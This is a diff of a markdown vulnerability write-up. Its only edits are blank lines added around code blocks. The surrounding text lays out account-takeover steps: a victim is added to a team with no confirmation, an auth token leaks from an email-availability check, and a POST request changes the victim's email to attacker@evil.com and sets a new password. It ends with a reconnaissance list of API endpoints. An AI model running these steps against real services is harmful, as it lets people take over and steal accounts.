@@ -61,6 +61,7 @@ Team invitations require no confirmation. Once target added to attacker's team, 
 **Step 2:** Create team under attacker's account.
 **Step 3:** Invite target by email. No confirmation — immediately added as member.
 **Step 4:** Call team data endpoint:
+
 ```json
 {
   "teamInfo": {
@@ -96,13 +97,16 @@ Email-existence check returns existing account's `auth_token` and `contact_id` i
 **Step 1:** Intercept email-availability check during registration.
 **Step 2:** Replace email with known victim email.
 **Step 3:** Extract `auth_token` and `contact_id` from `redirect_url` field:
+
 ```json
 {
   "redirect_url": "https://target.example.com/?auth_token=STOLEN_TOKEN&contact_id=12345&expire=1700000000"
 }
 ```
+
 **Step 4:** Open auth URL in incognito to authenticate as victim.
 **Step 5:** Profile modification via direct API call (UI requires password confirmation; API does not):
+
 ```http
 POST /api/account/update HTTP/1.1
 Host: target.example.com
@@ -110,9 +114,11 @@ Authorization: Bearer STOLEN_TOKEN
 
 {"email": "attacker@evil.com", "password": "newpassword"}
 ```
+
 ---
 
 ## Reconnaissance Checklist
+
 ```bash
 GET /api/user
 GET /api/me
